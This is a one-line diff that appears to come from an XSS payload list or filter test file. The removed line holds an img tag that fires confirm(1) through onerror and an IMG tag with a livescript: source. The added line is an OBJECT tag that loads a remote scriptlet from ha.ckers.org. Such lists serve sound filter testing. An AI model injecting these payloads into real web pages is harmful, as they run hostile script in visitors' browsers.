@@ -1,1 +1,1 @@
-<img border="0" src="x" onerror=confirm(1)" width="50" height="50"><IMG SRC="livescript:[code]">
+<OBJECT TYPE="text/x-scriptlet" DATA="http://ha.ckers.org/scriptlet.html"></OBJECT>
